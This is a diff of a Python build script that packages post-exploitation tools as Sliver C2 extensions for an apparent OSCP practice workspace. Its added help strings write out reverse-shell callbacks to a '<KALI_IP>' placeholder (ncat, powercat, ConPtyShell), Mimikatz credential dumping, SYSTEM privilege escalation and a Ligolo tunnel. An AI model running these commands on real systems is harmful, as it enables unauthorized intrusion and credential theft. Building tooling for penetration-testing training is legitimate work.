@@ -21,57 +21,64 @@ WINDOWS_FILES = [
     "SharpHound.exe", "SharpHound.exe.config", "Show-SnafflerColor.ps1",
     "Snaffler.exe", "winPEAS.bat", "winPEASany.exe",
 ]
+# (command_name, entrypoint, help). Help shows in Sliver; args that start with
+# a dash go after "--" as one quoted string, then read results with the
+# matching *-output command (fast tools print inline automatically).
 WIN_COMMANDS = [
-    ("oscp-godpotato", "OsCpGodPotato"),
-    ("oscp-mimikatz", "OsCpMimikatz"),
-    ("oscp-ncat", "OsCpNcat"),
-    ("oscp-printspoofer", "OsCpPrintSpoofer"),
-    ("oscp-rubeus", "OsCpRubeus"),
-    ("oscp-sharpdpapi", "OsCpSharpDPAPI"),
-    ("oscp-sharpgpoabuse", "OsCpSharpGPOAbuse"),
-    ("oscp-sharphound", "OsCpSharpHound"),
-    ("oscp-snaffler", "OsCpSnaffler"),
-    ("oscp-winpeas", "OsCpWinPEAS"),
-    ("oscp-winpeas-bat", "OsCpWinPEASBat"),
-    ("oscp-powerup", "OsCpPowerUp"),
-    ("oscp-privesccheck", "OsCpPrivescCheck"),
-    ("oscp-conpty", "OsCpConPty"),
-    ("oscp-powercat", "OsCpPowercat"),
-    ("oscp-snaffler-color", "OsCpSnafflerColor"),
-    ("oscp-tool-output", "OsCpToolOutput"),
-    ("oscp-tool-status", "OsCpToolStatus"),
+    ("oscp-godpotato", "OsCpGodPotato", "GodPotato: SeImpersonate -> SYSTEM. Ex: oscp-godpotato -- '-cmd \"cmd /c whoami\"'"),
+    ("oscp-mimikatz", "OsCpMimikatz", "Mimikatz. Ex: oscp-mimikatz -- '\"sekurlsa::logonpasswords\" exit'"),
+    ("oscp-ncat", "OsCpNcat", "Ncat. Ex: oscp-ncat -- '<KALI_IP> <PORT> -e cmd.exe'"),
+    ("oscp-printspoofer", "OsCpPrintSpoofer", "PrintSpoofer: SeImpersonate -> SYSTEM (non-interactive). Ex: oscp-printspoofer -- '-c \"whoami\"'"),
+    ("oscp-rubeus", "OsCpRubeus", "Rubeus Kerberos toolkit. Ex: oscp-rubeus -- 'triage'"),
+    ("oscp-sharpdpapi", "OsCpSharpDPAPI", "SharpDPAPI. Ex: oscp-sharpdpapi -- 'triage'"),
+    ("oscp-sharpgpoabuse", "OsCpSharpGPOAbuse", "SharpGPOAbuse. Ex: oscp-sharpgpoabuse -- '--help'"),
+    ("oscp-sharphound", "OsCpSharpHound", "SharpHound AD collector. Ex: oscp-sharphound -- '-c All'"),
+    ("oscp-snaffler", "OsCpSnaffler", "Snaffler share/cred hunter. Ex: oscp-snaffler -- '-s'"),
+    ("oscp-winpeas", "OsCpWinPEAS", "winPEAS enum (backgrounds; read with oscp-tool-output). Ex: oscp-winpeas"),
+    ("oscp-winpeas-bat", "OsCpWinPEASBat", "winPEAS .bat variant. Ex: oscp-winpeas-bat"),
+    ("oscp-powerup", "OsCpPowerUp", "PowerUp privesc checks. Ex: oscp-powerup"),
+    ("oscp-privesccheck", "OsCpPrivescCheck", "PrivescCheck. Ex: oscp-privesccheck"),
+    ("oscp-conpty", "OsCpConPty", "ConPtyShell callback. Ex: oscp-conpty -- '<KALI_IP> <PORT>'"),
+    ("oscp-powercat", "OsCpPowercat", "Powercat. Ex: oscp-powercat -- '-c <KALI_IP> -p <PORT> -e cmd'"),
+    ("oscp-snaffler-color", "OsCpSnafflerColor", "Snaffler with color output. Ex: oscp-snaffler-color"),
+    ("oscp-tool-output", "OsCpToolOutput", "Show a tool's output (defaults to the last tool run). Ex: oscp-tool-output [name]"),
+    ("oscp-tool-status", "OsCpToolStatus", "Status of all tools (RUNNING/FINISHED). Ex: oscp-tool-status [name]"),
 ]
 LINUX_COMMANDS = [
-    ("oscp-linpeas", "OsCpLinPEAS"),
-    ("oscp-lse", "OsCpLSE"),
-    ("oscp-pspy", "OsCpPspy"),
-    ("oscp-ligolo-agent", "OsCpLinuxLigolo"),
-    ("oscp-linux-output", "OsCpLinuxOutput"),
-    ("oscp-linux-status", "OsCpLinuxStatus"),
+    ("oscp-linpeas", "OsCpLinPEAS", "linPEAS enum (backgrounds; read with oscp-linux-output). Ex: oscp-linpeas"),
+    ("oscp-lse", "OsCpLSE", "linux-smart-enumeration. Ex: oscp-lse -- '-l1'"),
+    ("oscp-pspy", "OsCpPspy", "pspy process snooping (runs until killed). Ex: oscp-pspy"),
+    ("oscp-ligolo-agent", "OsCpLinuxLigolo", "Ligolo-ng agent -> your proxy. Ex: oscp-ligolo-agent -- '<KALI_IP>:<PORT>'"),
+    ("oscp-linux-output", "OsCpLinuxOutput", "Show a tool's output (defaults to the last tool run). Ex: oscp-linux-output [name]"),
+    ("oscp-linux-status", "OsCpLinuxStatus", "Status of all Linux tools. Ex: oscp-linux-status [name]"),
 ]
-SIFT_COMMANDS = [("oscp-sift", "OsCpSift"), ("oscp-sift-output", "OsCpSiftOutput"), ("oscp-sift-status", "OsCpSiftStatus")]
+SIFT_COMMANDS = [
+    ("oscp-sift", "OsCpSift", "Run Sift secret-scanner. Ex: oscp-sift -- '<args>' then oscp-sift-output"),
+    ("oscp-sift-output", "OsCpSiftOutput", "Show Sift output (defaults to the last run)."),
+    ("oscp-sift-status", "OsCpSiftStatus", "Show Sift status."),
+]
 
 
 def call(*argv):
     subprocess.run(argv, check=True)
 
 
-def package_manifest(name, commands, filename, os_name, description):
+def package_manifest(name, commands, filename, os_name):
     return {
         "name": name,
-        "version": "1.0.5",
+        "version": "1.0.6",
         "extension_author": "OSCP workspace",
         "original_author": "Third-party tool authors; see THIRD_PARTY.md",
         "repo_url": REPO_URL,
         "commands": [
             {
                 "command_name": command,
-                "help": description,
+                "help": chelp,
                 "entrypoint": entrypoint,
                 "files": [{"os": os_name, "arch": "amd64", "path": filename}],
-                "arguments": [{"name": "args", "type": "string", "desc": "Tool name or arguments", "optional": True}],
+                "arguments": [{"name": "args", "type": "string", "desc": "args", "optional": True}],
             }
-            for command, entrypoint in commands
+            for command, entrypoint, chelp in commands
         ],
     }
 
@@ -115,7 +122,7 @@ def windows_core(tools, out):
     packages = []
     for name, commands in [("oscp-windows-tools-a", WIN_COMMANDS[:8]),
                            ("oscp-windows-tools-b", WIN_COMMANDS[8:])]:
-        manifest = package_manifest(name, commands, dll.name, "windows", "OSCP target tool")
+        manifest = package_manifest(name, commands, dll.name, "windows")
         packages.append(create_archive(out, commands[0][0], manifest, dll))
     return packages
 
@@ -137,7 +144,7 @@ def linux_core(tools, out):
     )
     binary = out / "linux-toolbox.so"
     call("gcc", "-std=c11", "-O2", "-fPIC", "-shared", "-s", "-o", str(binary), str(HERE / "linux.c"), str(assembly))
-    manifest = package_manifest("oscp-linux-tools", LINUX_COMMANDS, binary.name, "linux", "OSCP target tool")
+    manifest = package_manifest("oscp-linux-tools", LINUX_COMMANDS, binary.name, "linux")
     return [create_archive(out, "oscp-linpeas", manifest, binary)]
 
 
@@ -151,7 +158,7 @@ def windows_sift(tools, out):
     call("x86_64-w64-mingw32-windres", str(resource), "-O", "coff", "-o", str(object_path))
     dll = out / "sift-toolbox.dll"
     call("x86_64-w64-mingw32-gcc", "-std=c11", "-O2", "-shared", "-s", "-DTOOLBOX_SIFT", "-o", str(dll), str(HERE / "windows.c"), str(object_path))
-    manifest = package_manifest("oscp-sift", SIFT_COMMANDS, dll.name, "windows", "OSCP target tool")
+    manifest = package_manifest("oscp-sift", SIFT_COMMANDS, dll.name, "windows")
     return [create_archive(out, "oscp-sift", manifest, dll)]
 
 
